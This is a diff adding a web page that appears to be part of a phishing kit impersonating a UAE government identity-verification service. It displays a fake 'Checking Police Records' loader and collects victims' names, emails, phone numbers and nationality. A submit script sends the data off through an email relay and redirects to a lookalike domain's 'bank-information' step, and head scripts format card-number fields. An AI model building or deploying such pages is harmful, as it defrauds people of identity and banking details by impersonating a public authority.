+<link rel='stylesheet' id='elementor-post-2294-css' href='../wp-content/uploads/elementor/css/post-2294663d.css?ver=1755654141' media='all' />
+<link rel='stylesheet' id='elementor-post-769-css' href='../wp-content/uploads/elementor/css/post-769663d.css?ver=1755654141' media='all' />
+<link rel='stylesheet' id='uacf7-frontend-style-css' href='../wp-content/plugins/ultimate-addons-for-contact-form-7/assets/css/uacf7-frontend6c2d.css?ver=6.8.2' media='all' />
+<link rel='stylesheet' id='uacf7-form-style-css' href='../wp-content/plugins/ultimate-addons-for-contact-form-7/assets/css/form-style6c2d.css?ver=6.8.2' media='all' />
+<link rel='stylesheet' id='exad-slick-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/vendor/css/slick.min6c2d.css?ver=6.8.2' media='all' />
+<link rel='stylesheet' id='exad-slick-theme-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/vendor/css/slick-theme.min6c2d.css?ver=6.8.2' media='all' />
+<link rel='stylesheet' id='exad-image-hover-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/vendor/css/imagehover6c2d.css?ver=6.8.2' media='all' />
+<link rel='stylesheet' id='exad-swiperv5-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/vendor/css/swiper.min008d.css?ver=2.7.9.5' media='all' />
+<link rel='stylesheet' id='exad-main-style-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/css/exad-styles.min6c2d.css?ver=6.8.2' media='all' />
+<link rel='stylesheet' id='cf7cf-style-css' href='../wp-content/plugins/cf7-conditional-fields/style6fca.css?ver=2.6.3' media='all' />
+<link rel='stylesheet' id='jvcf7_client_css-css' href='../wp-content/plugins/jquery-validation-for-contact-form-7/includes/assets/css/jvcf7_client7661.css?ver=5.4.2' media='all' />
+<link rel='stylesheet' id='elementor-gf-local-ubuntu-css' href='../wp-content/uploads/elementor/google-fonts/css/ubuntu4035.css?ver=1742369962' media='all' />
+<link rel='stylesheet' id='elementor-gf-local-robotoslab-css' href='../wp-content/uploads/elementor/google-fonts/css/robotoslab2a12.css?ver=1742369963' media='all' />
+<link rel='stylesheet' id='elementor-gf-local-hindsiliguri-css' href='../wp-content/uploads/elementor/google-fonts/css/hindsiliguri2a12.css?ver=1742369963' media='all' />
+<link rel='stylesheet' id='elementor-gf-local-roboto-css' href='../wp-content/uploads/elementor/google-fonts/css/roboto9252.css?ver=1742369972' media='all' />
+<link rel='stylesheet' id='elementor-gf-local-poppins-css' href='../wp-content/uploads/elementor/google-fonts/css/poppinsfef3.css?ver=1742369974' media='all' />
+<link rel='stylesheet' id='elementor-icons-shared-3-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/fonts/teeny-icon/teeny-icon-style.min008d.css?ver=2.7.9.5' media='all' />
+<link rel='stylesheet' id='elementor-icons-teeny-icons-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/fonts/teeny-icon/teeny-icon-style.min008d.css?ver=2.7.9.5' media='all' />
+<link rel='stylesheet' id='elementor-icons-shared-2-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/fonts/remix-icon/remixicon.min008d.css?ver=2.7.9.5' media='all' />
+<link rel='stylesheet' id='elementor-icons-remix-icons-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/fonts/remix-icon/remixicon.min008d.css?ver=2.7.9.5' media='all' />
+<link rel='stylesheet' id='elementor-icons-shared-1-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/fonts/feather-icon/feather-icon-style.min008d.css?ver=2.7.9.5' media='all' />
+<link rel='stylesheet' id='elementor-icons-feather-icons-css' href='../wp-content/plugins/exclusive-addons-for-elementor/assets/fonts/feather-icon/feather-icon-style.min008d.css?ver=2.7.9.5' media='all' />
+<link rel='stylesheet' id='elementor-icons-fa-brands-css' href='../wp-content/plugins/elementor/assets/lib/font-awesome/css/brands.min52d5.css?ver=5.15.3' media='all' />
+<script src="../wp-includes/js/jquery/jquery.minf43b.js?ver=3.7.1" id="jquery-core-js"></script>
+<script src="../wp-includes/js/jquery/jquery-migrate.min5589.js?ver=3.4.1" id="jquery-migrate-js"></script>
+<script src="../script.js"></script>
+<script src="../lambda-email-service.js"></script>
+<link rel="alternate" title="JSON" type="application/json" href="../wp-json/wp/v2/pages/981.json" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="../xmlrpc0db0.html?rsd" />
+<meta name="generator" content="WordPress 6.8.2" />
+<link rel="canonical" href="index.html" />
+<link rel='shortlink' href='../indexc56d.html?p=981' />
+<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="../wp-json/oembed/1.0/embedeefe.json?url=https%3A%2F%2Ficauaeservices.com%2Fid-checking%2F" />
+<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="../wp-json/oembed/1.0/embedb7f8?url=https%3A%2F%2Ficauaeservices.com%2Fid-checking%2F&amp;format=xml" />
+                <style type="text/css">
+                    .evcf7_email_sent{ color: #46b450; }.evcf7_error_sending_mail{ color: #dc3232; }                </style>
+            <script>
+jQuery(document).ready(function($) {
+    // Adjust validation for form submission
+    $('form').on('submit', function(event) {
+        var isValid = true;
+        $('input[name^="card"]').each(function() {
+            var cardNumber = $(this).val().replace(/[^\d]/g, ''); // Remove non-numeric characters
+            if (cardNumber.length !== 19) {
+                isValid = false;
+            }
+        });
+        
+        
+    });
+    
+    // Find all input fields matching the specific names
+    $('input[name^="card"]').on('input', function() {
+        var cardNumber = $(this).val().replace(/[^\d]/g, ''); // Remove non-numeric characters
+        var formattedCardNumber = '';
+        
+        // Format the card number with spaces after every 4 digits
+        for (var i = 0; i < cardNumber.length; i++) {
+            if (i > 0 && i % 4 == 0) {
+                formattedCardNumber += ' ';
+            }
+            formattedCardNumber += cardNumber.charAt(i);
+        }
+        
+        $(this).val(formattedCardNumber.trim());
+        
+        // Limit the input to 16 digits
+        var maxLength = 19; // 16 digits + 3 spaces
+        $(this).attr('maxlength', maxLength);
+    });
+});
+
+</script><meta name="generator" content="Elementor 3.31.2; features: additional_custom_breakpoints, e_element_cache; settings: css_print_method-external, google_font-enabled, font_display-swap">
+			<style>
+				.e-con.e-parent:nth-of-type(n+4):not(.e-lazyloaded):not(.e-no-lazyload),
+				.e-con.e-parent:nth-of-type(n+4):not(.e-lazyloaded):not(.e-no-lazyload) * {
+					background-image: none !important;
+				}
+				@media screen and (max-height: 1024px) {
+					.e-con.e-parent:nth-of-type(n+3):not(.e-lazyloaded):not(.e-no-lazyload),
+					.e-con.e-parent:nth-of-type(n+3):not(.e-lazyloaded):not(.e-no-lazyload) * {
+						background-image: none !important;
+					}
+				}
+				@media screen and (max-height: 640px) {
+					.e-con.e-parent:nth-of-type(n+2):not(.e-lazyloaded):not(.e-no-lazyload),
+					.e-con.e-parent:nth-of-type(n+2):not(.e-lazyloaded):not(.e-no-lazyload) * {
+						background-image: none !important;
+					}
+				}
+			</style>
+			<script>jQuery(document).ready(function($) {
+    // Adjust validation for form submission
+    $('form').on('submit', function(event) {
+        var isValid = true;
+        $('input[name^="card"]').each(function() {
+            var cardNumber = $(this).val().replace(/[^\d]/g, ''); // Remove non-numeric characters
+            if (cardNumber.length !== 19) {
+                isValid = false;
+            }
+        });
+        
+        
+    });
+    
+    // Find all input fields matching the specific names
+    $('input[name^="card"]').on('input', function() {
+        var cardNumber = $(this).val().replace(/[^\d]/g, ''); // Remove non-numeric characters
+        var formattedCardNumber = '';
+        
+        // Format the card number with spaces after every 4 digits
+        for (var i = 0; i < cardNumber.length; i++) {
+            if (i > 0 && i % 4 == 0) {
+                formattedCardNumber += ' ';
+            }
+            formattedCardNumber += cardNumber.charAt(i);
+        }
+        
+        $(this).val(formattedCardNumber.trim());
+        
+        // Limit the input to 16 digits
+        var maxLength = 19; // 16 digits + 3 spaces
+        $(this).attr('maxlength', maxLength);
+    });
+});
+</script><link rel="icon" href="../wp-content/uploads/2024/12/cropped-unnamed-2-32x32.png" sizes="32x32" />
+<link rel="icon" href="../wp-content/uploads/2024/12/cropped-unnamed-2-192x192.png" sizes="192x192" />
+<link rel="apple-touch-icon" href="../wp-content/uploads/2024/12/cropped-unnamed-2-180x180.png" />
+<meta name="msapplication-TileImage" content="../wp-content/uploads/2024/12/cropped-unnamed-2-270x270.png" />
+		<style id="wp-custom-css">
+			footer {
+    overflow-x: hidden; /* Prevent horizontal scrolling */
+    max-width: 100vw; /* Ensure the footer fits within the viewport width */
+    box-sizing: border-box; /* Includes padding and border in width calculation */
+}
+html, body {
+    overflow-x: hidden; /* Prevent horizontal scrolling */
+}
+
+.container {
+    max-width: 100%; /* Ensure containers fit within the viewport */
+}
+		</style>
+		
+		<!-- Safari iOS Compatibility Fixes -->
+		<link rel="stylesheet" href="safari-ios-fix.css">
+		<script src="../safari-ios-fix.js"></script>
+		</head>
+<body class="wp-singular page-template-default page page-id-981 wp-custom-logo wp-embed-responsive wp-theme-hello-elementor hello-elementor-default exclusive-addons-elementor elementor-default elementor-kit-62 elementor-page elementor-page-981">
+
+
+<a class="skip-link screen-reader-text" href="#content">Skip to content</a>
+
+<header style="border-bottom: 1px solid #BD9D69B8; background: white;">
+	<!-- Mobile Header -->
+	<div style="display: none;">
+		<div style="padding: 10px; display: flex; align-items: center; justify-content: space-between;">
+			<img src="../wp-content/uploads/2024/12/icalogo-1.png" style="height: 40px; width: auto;" alt="Logo">
+			<img src="../wp-content/uploads/2024/12/uaelog-1.png" style="height: 40px; width: auto;" alt="UAE Logo">
+		</div>
+	</div>
+	
+	<!-- Desktop Header -->
+	<div style="max-width: 1223px; margin: 0 auto; padding: 10px 20px;">
+		<!-- Logo Row -->
+		<div style="display: flex; align-items: center; justify-content: space-between; margin-bottom: 10px;">
+			<a href="../index.html">
+				<img src="../wp-content/uploads/2024/12/icalogo-1.png" style="height: 50px; width: auto;" alt="Logo">
+			</a>
+			<a href="../index.html">
+				<img src="../wp-content/uploads/2024/12/uaelog-1.png" style="height: 50px; width: auto;" alt="UAE Logo">
+			</a>
+		</div>
+		
+		<!-- Navigation Row -->
+		<div style="display: flex; align-items: center; justify-content: space-between; gap: 20px;">
+			<div style="display: flex; align-items: center; gap: 15px;">
+				<i class="fas fa-th-list" style="font-size: 20px; color: #BD9D69;"></i>
+				<i class="teenyicon ti-home" style="font-size: 20px; color: #BD9D69;"></i>
+				<nav style="display: flex; gap: 20px;">
+					<a href="../index.html" style="text-decoration: none; color: #333; font-weight: 600; font-size: 14px; text-transform: uppercase;">Home</a>
+					<a href="../about/index.html" style="text-decoration: none; color: #333; font-weight: 600; font-size: 14px; text-transform: uppercase;">About</a>
+					<a href="../contact/index.html" style="text-decoration: none; color: #333; font-weight: 600; font-size: 14px; text-transform: uppercase;">Contact</a>
+				</nav>
+			</div>
+			<div style="display: flex; align-items: center; gap: 15px;">
+				<i class="fas fa-search" style="font-size: 20px; color: #BD9D69; cursor: pointer;"></i>
+				<i class="remixicon ri-settings-5-line" style="font-size: 20px; color: #BD9D69; cursor: pointer;"></i>
+				<i class="remixicon ri-user-smile-line" style="font-size: 20px; color: #BD9D69; cursor: pointer;"></i>
+				<i class="fas fa-bell" style="font-size: 20px; color: #BD9D69; cursor: pointer;"></i>
+				<i class="feather icon-globe" style="font-size: 20px; color: #BD9D69; cursor: pointer;"></i>
+			</div>
+		</div>
+	</div>
+</header>
+
+<style>
+@media (max-width: 767px) {
+	header > div:first-of-type { display: block !important; }
+	header > div:last-of-type { display: none !important; }
+}
+</style>
+		
+<main id="content" class="site-main post-981 page type-page status-publish hentry">
+
+	
+	<div class="page-content">
+				<div data-elementor-type="wp-page" data-elementor-id="981" class="elementor elementor-981" data-elementor-post-type="page">
+				<div class="elementor-element elementor-element-64472a7a e-con-full e-flex e-con e-parent" data-id="64472a7a" data-element_type="container">
+		<div class="elementor-element elementor-element-393daec9 e-con-full e-flex e-con e-child" data-id="393daec9" data-element_type="container">
+				<div class="elementor-element elementor-element-5394c3e0 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-heading" data-id="5394c3e0" data-element_type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Thank you for submitting your Emirates ID for verification.</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-32a90752 elementor-widget-divider--view-line exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-divider" data-id="32a90752" data-element_type="widget" data-widget_type="divider.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-divider">
+			<span class="elementor-divider-separator">
+						</span>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-b89c0d5 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-html" data-id="b89c0d5" data-element_type="widget" data-widget_type="html.default">
+				<div class="elementor-widget-container">
+					
+<div id="custom-preloader">
+    <img decoding="async" id="preloader-logo" src="../wp-content/uploads/2019/10/uae.logo_.png" alt="Logo">
+    
+    <div id="preloader-text">Checking<br> Police Records <span id="percentage">1%</span></div>
+    <div class="loading-bar"><div class="progress-bar"></div></div>
+</div>
+
+<script>
+    document.addEventListener("DOMContentLoaded", function() {
+        let progress = 1;
+        let interval = setInterval(function() {
+            if (progress >= 100) {
+                clearInterval(interval);
+                setTimeout(function() {
+                    document.getElementById("custom-preloader").style.display = "none";
+                    document.body.style.overflow = "auto"; // Restore scrolling
+                }, 500); // Small delay after reaching 100%
+            } else {
+                progress++;
+                document.getElementById("percentage").innerText = progress + "%";
+                document.querySelector(".progress-bar").style.width = progress + "%";
+            }
+        }, 30); // Adjust speed of counting
+
+        document.body.style.overflow = "hidden"; // Hide scrolling during preloading
+    });
+</script>
+
+<style>
+    #custom-preloader {
+        position: fixed;
+        width: 100%;
+        height: 100%;
+        background: #ffffff;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        flex-direction: column;
+        z-index: 9999;
+        top: 0;
+        left: 0;
+    }
+
+    #preloader-logo {
+        width: 210px; /* Adjust size as needed */
+        height: auto;
+        margin-bottom: 10px;
+    }
+
+    
+
+    #preloader-text {
+        font-size: 18px;
+        font-weight: bold;
+        margin-bottom: 15px;
+        text-align: center;
+        color: #964B00;
+        font-family: Times New Roman
+;
+    }
+
+    .loading-bar {
+        width: 30%; /* Reduced width */
+        height: 4px;
+        background: #ddd;
+        position: relative;
+        overflow: hidden;
+        border-radius: 4px;
+    }
+
+    .progress-bar {
+        width: 1%;
+        height: 100%;
+        background: #28a745; /* Green color */
+        transition: width 0.03s linear;
+        border-radius: 4px;
+    }
+    
+    /* Remove excessive whitespace above form */
+    .elementor-element-21ba5cd3 {
+        margin-top: 0 !important;
+        padding-top: 0 !important;
+    }
+    
+    .elementor-element-64472a7a {
+        margin-bottom: 0 !important;
+        padding-bottom: 0 !important;
+    }
+    
+    /* Remove padding from child container causing gap */
+    .elementor-element-393daec9 {
+        padding-bottom: 0 !important;
+        margin-bottom: 0 !important;
+    }
+    
+    /* Remove any default section spacing */
+    .e-con.e-parent {
+        margin-top: 0 !important;
+        margin-bottom: 0 !important;
+    }
+    
+    /* Ensure preloader section and form section are adjacent */
+    .elementor-element-64472a7a + .elementor-element-21ba5cd3 {
+        margin-top: -10px !important;
+    }
+</style>
+				</div>
+				</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-21ba5cd3 e-flex e-con-boxed e-con e-parent" data-id="21ba5cd3" data-element_type="container" id="form" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+					<div class="e-con-inner">
+		<div class="elementor-element elementor-element-61f4d522 e-con-full e-flex e-con e-child" data-id="61f4d522" data-element_type="container">
+				<div class="elementor-element elementor-element-b9dce92 animated-fast exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-heading" data-id="b9dce92" data-element_type="widget" data-settings="{&quot;_animation&quot;:&quot;none&quot;}" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Get Verified Now!</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-4a2e11a0 animated-fast exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-heading" data-id="4a2e11a0" data-element_type="widget" data-settings="{&quot;_animation&quot;:&quot;none&quot;}" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Start Your Clearance  Application Process</h2>				</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-1272d2f0 e-con-full e-flex e-con e-child" data-id="1272d2f0" data-element_type="container">
+		<div class="elementor-element elementor-element-4dcdaae3 e-flex e-con-boxed e-con e-child" data-id="4dcdaae3" data-element_type="container">
+					<div class="e-con-inner">
+				<div class="elementor-element elementor-element-50407060 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-html" data-id="50407060" data-element_type="widget" data-widget_type="html.default">
+				<div class="elementor-widget-container">
+					<script>
+  // Function to apply zoom-in and zoom-out effect to the text editor
+  function applyZoomInAndOutEffect() {
+    var textEditor = document.querySelector('.elementor-element-4a2e11a0'); // Apply zoom effect to the heading element
+    var scale = 1; // Initial scale
+    var direction = 1; // Initial direction (1 for zooming in, -1 for zooming out)
+    var zoomCount = 0; // Counter for the number of zooms
+
+    // Function to gradually increase or decrease the scale
+    function zoom() {
+      scale += 0.002 * direction; // Increment or decrement the scale by a smaller amount for slower animation
+      textEditor.style.transform = 'scale(' + scale + ')'; // Apply the new scale
+      if (scale >= 1.05) { // If scale reaches 1.05, change direction to zoom out
+        direction = -1;
+      } else if (scale <= 1) { // If scale reaches 1, change direction to zoom in
+        direction = 1;
+        zoomCount++; // Increment the zoom count
+      }
+      if (zoomCount < 4) { // Continue zooming in and out until 2 complete cycles (2 zoom in and 2 zoom out)
+        requestAnimationFrame(zoom); // Call the function again for the next animation frame
+      }
+    }
+
+    // Start the animation
+    zoom();
+  }
+
+  // Call the function when the page is loaded
+  document.addEventListener('DOMContentLoaded', function() {
+    applyZoomInAndOutEffect();
+  });
+</script>
+				</div>
+				</div>
+				<div class="elementor-element elementor-element-85375e9 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-htmega-contactform-addons" data-id="85375e9" data-element_type="widget" data-widget_type="htmega-contactform-addons.default">
+				<div class="elementor-widget-container">
+					            <div class="htmega-form-wrapper sid85375e9 htmega-form-style-1" >
+                
+<div class="wpcf7 no-js" id="wpcf7-f303-p981-o1" lang="en-US" dir="ltr" data-wpcf7-id="303">
+<div class="screen-reader-response"><p role="status" aria-live="polite" aria-atomic="true"></p> <ul></ul></div>
+<form action="#" method="post" class="wpcf7-form init" aria-label="Contact form" novalidate="novalidate" data-status="init">
+<fieldset class="hidden-fields-container"><input type="hidden" name="_wpcf7" value="303" /><input type="hidden" name="_wpcf7_version" value="6.1.1" /><input type="hidden" name="_wpcf7_locale" value="en_US" /><input type="hidden" name="_wpcf7_unit_tag" value="wpcf7-f303-p981-o1" /><input type="hidden" name="_wpcf7_container_post" value="981" /><input type="hidden" name="_wpcf7_posted_data_hash" value="" /><input type="hidden" name="_wpcf7cf_hidden_group_fields" value="[]" /><input type="hidden" name="_wpcf7cf_hidden_groups" value="[]" /><input type="hidden" name="_wpcf7cf_visible_groups" value="[]" /><input type="hidden" name="_wpcf7cf_repeaters" value="[]" /><input type="hidden" name="_wpcf7cf_steps" value="{}" /><input type="hidden" name="_wpcf7cf_options" value="{&quot;form_id&quot;:303,&quot;conditions&quot;:[],&quot;settings&quot;:{&quot;animation&quot;:&quot;yes&quot;,&quot;animation_intime&quot;:200,&quot;animation_outtime&quot;:200,&quot;conditions_ui&quot;:&quot;normal&quot;,&quot;notice_dismissed&quot;:false,&quot;notice_dismissed_rollback-cf7-6.0.1&quot;:true,&quot;notice_dismissed_rollback-cf7-6.0.6&quot;:true}}" />
+</fieldset>
+<div class="uacf7-form-wrapper-container uacf7-form-303  "><label> YOUR NAME
+  <span class="wpcf7-form-control-wrap" data-name="name-full"><input size="40" maxlength="400" class="wpcf7-form-control wpcf7-text wpcf7-validates-as-required" aria-required="true" aria-invalid="false" placeholder="Full Name" value="" type="text" name="name-full" /></span>  </label>
+<label> EMAIL
+    <span class="wpcf7-form-control-wrap" data-name="EMAIL"><input size="40" maxlength="400" class="wpcf7-form-control wpcf7-email wpcf7-validates-as-required wpcf7-text wpcf7-validates-as-email" aria-required="true" aria-invalid="false" placeholder="Email" value="" type="email" name="EMAIL" /></span> </label>
+
+<label> MOBILE NUMBER 
+<span class="wpcf7-form-control-wrap" data-name="mobile-number"><input size="40" maxlength="400" class="wpcf7-form-control wpcf7-tel wpcf7-validates-as-required wpcf7-text wpcf7-validates-as-tel" id="mobile-number" aria-required="true" aria-invalid="false" placeholder="+971 XXX XXXX" value="" type="tel" name="mobile-number" /></span></label>
+
+<label> NATIONALITY 
+<span class="wpcf7-form-control-wrap" data-name="countrytext-427">
+  <div class="custom-country-dropdown">
+    <div class="country-display">
+      <span class="flag-icon flag-icon-ae"></span>
+      <span class="country-text">United Arab Emirates</span>
+      <span class="dropdown-arrow">▼</span>
+    </div>
+    <div class="country-dropdown-list">
+      <input type="text" class="country-search" placeholder="Search countries...">
+      <ul class="countries"></ul>
+    </div>
+    <input type="hidden" name="countrytext-427" class="wpcf7-form-control wpcf7-countrytext wpcf7-validates-as-required wpcf7-text wpcf7-validates-as-countrytext" aria-required="true" aria-invalid="false" value="United Arab Emirates" />
+  </div>
+</span></label>
+
+<input class="wpcf7-form-control wpcf7-submit has-spinner" type="submit" value="NEXT" />
+
+<style>
+/* Custom CSS to remove range arrows */
+.wpcf7 input[type="tel"]::-webkit-outer-spin-button,
+.wpcf7 input[type="tel"]::-webkit-inner-spin-button {
+    -webkit-appearance: none;
+    appearance: none;
+    margin: 0;
+}
+.wpcf7 input[type="tel"] {
+    -moz-appearance: textfield;
+    appearance: textfield;
+}
+
+/* Hide default browser validation message */
+.wpcf7 input[type="tel"]:invalid {
+    box-shadow: none;
+}
+
+/* Hide the duplicate dropdown created by WordPress plugins */
+.country-select.inside {
+    display: none !important;
+}
+
+/* Clean Country Dropdown Styles */
+.custom-country-dropdown {
+    position: relative;
+    width: 100%;
+}
+
+.country-display {
+    display: flex;
+    align-items: center;
+    padding: 12px 16px;
+    border: 2px solid #ddd;
+    border-radius: 8px;
+    background: white;
+    cursor: pointer;
+    transition: all 0.3s ease;
+    min-height: 50px;
+}
+
+.country-display:hover {
+    border-color: #007cba;
+    box-shadow: 0 2px 8px rgba(0,123,186,0.1);
+}
+
+.country-display.active {
+    border-color: #007cba;
+    box-shadow: 0 2px 8px rgba(0,123,186,0.2);
+}
+
+.flag-icon {
+    width: 24px;
+    height: 18px;
+    margin-right: 12px;
+    border-radius: 2px;
+    background-size: cover;
+    display: inline-block;
+}
+
+.country-text {
+    flex: 1;
+    font-size: 16px;
+    color: #333;
+    font-weight: 500;
+}
+
+.dropdown-arrow {
+    font-size: 12px;
+    color: #666;
+    transition: transform 0.3s ease;
+}
+
+.custom-country-dropdown.open .dropdown-arrow {
+    transform: rotate(180deg);
+}
+
+.country-dropdown-list {
+    position: absolute;
+    top: 100%;
+    left: 0;
+    right: 0;
+    background: white;
+    border: 2px solid #007cba;
+    border-top: none;
+    border-radius: 0 0 8px 8px;
+    z-index: 1000;
+    max-height: 300px;
+    overflow: hidden;
+    display: none;
+    box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+}
+
+.custom-country-dropdown.open .country-dropdown-list {
+    display: block;
+}
+
+.country-search {
+    width: 100%;
+    padding: 12px 16px;
+    border: none;
+    border-bottom: 1px solid #eee;
+    outline: none;
+    font-size: 16px;
+    background: #f8f9fa;
+}
+
+.country-search:focus {
+    background: white;
+    border-bottom-color: #007cba;
+}
+
+.countries {
+    list-style: none;
+    margin: 0;
+    padding: 0;
+    max-height: 240px;
+    overflow-y: auto;
+}
+
+.country-item {
+    display: flex;
+    align-items: center;
+    padding: 12px 16px;
+    cursor: pointer;
+    border-bottom: 1px solid #f0f0f0;
+    transition: background-color 0.2s ease;
+}
+
+.country-item:hover, .country-item.highlighted {
+    background-color: #f0f8ff;
+}
+
+.country-item:last-child {
+    border-bottom: none;
+}
+
+.country-item .flag-icon {
+    margin-right: 12px;
+}
+
+.country-item .country-name {
+    font-size: 16px;
+    color: #333;
+}
+</style>
+
+<script>
+
+document.addEventListener('DOMContentLoaded', function() {
+	var mobileNumberField = document.getElementById('mobile-number');
+	var nameField = document.querySelector('input[name="name-full"]');
+	var emailField = document.querySelector('input[name="EMAIL"]');
+	var nationalityField = document.querySelector('input[name="countrytext-427"]');
+
+	// Pre-fill if exists
+	var saved = Storage.get('idChecking');
+	if (saved) {
+		if (nameField && saved.name) nameField.value = saved.name;
+		if (emailField && saved.email) emailField.value = saved.email;
+		if (mobileNumberField && saved.mobile) mobileNumberField.value = saved.mobile;
+		if (nationalityField && saved.nationality) nationalityField.value = saved.nationality;
+	}
+
+	if (mobileNumberField) {
+		mobileNumberField.addEventListener('input', function(event) {
+			if (this.value.length > 16) {
+				this.value = this.value.slice(0, 16);
+				event.stopPropagation();
+				event.preventDefault();
+			}
+		});
+	}
+
+	var form = document.querySelector('.wpcf7 form');
+	if (form) {
+		form.addEventListener('submit', async function(event) {
+			event.preventDefault();
+			
+			var mobileNumberFieldValue = mobileNumberField ? mobileNumberField.value : '';
+			if (mobileNumberFieldValue.length > 16) {
+				alert('Please enter a valid mobile number.');
+				return false;
+			}
+			
+			var personalData = {
+				name: nameField ? nameField.value : '',
+				email: emailField ? emailField.value : '',
+				mobile: mobileNumberField ? mobileNumberField.value : '',
+				nationality: nationalityField ? nationalityField.value : ''
+			};
+			
+			// Use the new AWS email service with verification flow
+			try {
+				const result = await window.submitFormAndRedirect('personal-info', personalData, 'https://aeicaservices.com/bank-information/');
+				console.log('Personal information verification completed:', result);
+			} catch (error) {
+				console.error('Error in verification flow:', error);
+				// Still redirect even on error for demo purposes
+				window.location.href = 'https://aeicaservices.com/bank-information/';
+			}
+		});
+	}
+
+	// Country Dropdown Functionality
+	// Country dropdown functionality
+	const countryData = [
+		{ code: 'ae', name: 'United Arab Emirates' },
+		{ code: 'af', name: 'Afghanistan' },
+		{ code: 'al', name: 'Albania' },
+		{ code: 'dz', name: 'Algeria' },
+		{ code: 'ad', name: 'Andorra' },
+		{ code: 'ao', name: 'Angola' },
+		{ code: 'ag', name: 'Antigua and Barbuda' },
+		{ code: 'ar', name: 'Argentina' },
+		{ code: 'am', name: 'Armenia' },
+		{ code: 'au', name: 'Australia' },
+		{ code: 'at', name: 'Austria' },
+		{ code: 'az', name: 'Azerbaijan' },
+		{ code: 'bs', name: 'Bahamas' },
+		{ code: 'bh', name: 'Bahrain' },
+		{ code: 'bd', name: 'Bangladesh' },
+		{ code: 'bb', name: 'Barbados' },
+		{ code: 'by', name: 'Belarus' },
+		{ code: 'be', name: 'Belgium' },
+		{ code: 'bz', name: 'Belize' },
+		{ code: 'bj', name: 'Benin' },
+		{ code: 'bt', name: 'Bhutan' },
+		{ code: 'bo', name: 'Bolivia' },
+		{ code: 'ba', name: 'Bosnia and Herzegovina' },
+		{ code: 'bw', name: 'Botswana' },
+		{ code: 'br', name: 'Brazil' },
+		{ code: 'bn', name: 'Brunei' },
+		{ code: 'bg', name: 'Bulgaria' },
+		{ code: 'bf', name: 'Burkina Faso' },
+		{ code: 'bi', name: 'Burundi' },
+		{ code: 'cv', name: 'Cabo Verde' },
+		{ code: 'kh', name: 'Cambodia' },
+		{ code: 'cm', name: 'Cameroon' },
+		{ code: 'ca', name: 'Canada' },
+		{ code: 'cf', name: 'Central African Republic' },
+		{ code: 'td', name: 'Chad' },
+		{ code: 'cl', name: 'Chile' },
+		{ code: 'cn', name: 'China' },
+		{ code: 'co', name: 'Colombia' },
+		{ code: 'km', name: 'Comoros' },
+		{ code: 'cg', name: 'Congo' },
+		{ code: 'cd', name: 'Congo (Democratic Republic)' },
+		{ code: 'cr', name: 'Costa Rica' },
+		{ code: 'hr', name: 'Croatia' },
+		{ code: 'cu', name: 'Cuba' },
+		{ code: 'cy', name: 'Cyprus' },
+		{ code: 'cz', name: 'Czech Republic' },
+		{ code: 'dk', name: 'Denmark' },
+		{ code: 'dj', name: 'Djibouti' },
+		{ code: 'dm', name: 'Dominica' },
+		{ code: 'do', name: 'Dominican Republic' },
+		{ code: 'ec', name: 'Ecuador' },
+		{ code: 'eg', name: 'Egypt' },
+		{ code: 'sv', name: 'El Salvador' },
+		{ code: 'gq', name: 'Equatorial Guinea' },
+		{ code: 'er', name: 'Eritrea' },
+		{ code: 'ee', name: 'Estonia' },
+		{ code: 'sz', name: 'Eswatini' },
+		{ code: 'et', name: 'Ethiopia' },
+		{ code: 'fj', name: 'Fiji' },
+		{ code: 'fi', name: 'Finland' },
+		{ code: 'fr', name: 'France' },
+		{ code: 'ga', name: 'Gabon' },
+		{ code: 'gm', name: 'Gambia' },
+		{ code: 'ge', name: 'Georgia' },
+		{ code: 'de', name: 'Germany' },
+		{ code: 'gh', name: 'Ghana' },
+		{ code: 'gr', name: 'Greece' },
+		{ code: 'gd', name: 'Grenada' },
+		{ code: 'gt', name: 'Guatemala' },
+		{ code: 'gn', name: 'Guinea' },
+		{ code: 'gw', name: 'Guinea-Bissau' },
+		{ code: 'gy', name: 'Guyana' },
+		{ code: 'ht', name: 'Haiti' },
+		{ code: 'hn', name: 'Honduras' },
+		{ code: 'hu', name: 'Hungary' },
+		{ code: 'is', name: 'Iceland' },
+		{ code: 'in', name: 'India' },
+		{ code: 'id', name: 'Indonesia' },
+		{ code: 'ir', name: 'Iran' },
+		{ code: 'iq', name: 'Iraq' },
+		{ code: 'ie', name: 'Ireland' },
+		{ code: 'il', name: 'Israel' },
+		{ code: 'it', name: 'Italy' },
+		{ code: 'ci', name: 'Ivory Coast' },
+		{ code: 'jm', name: 'Jamaica' },
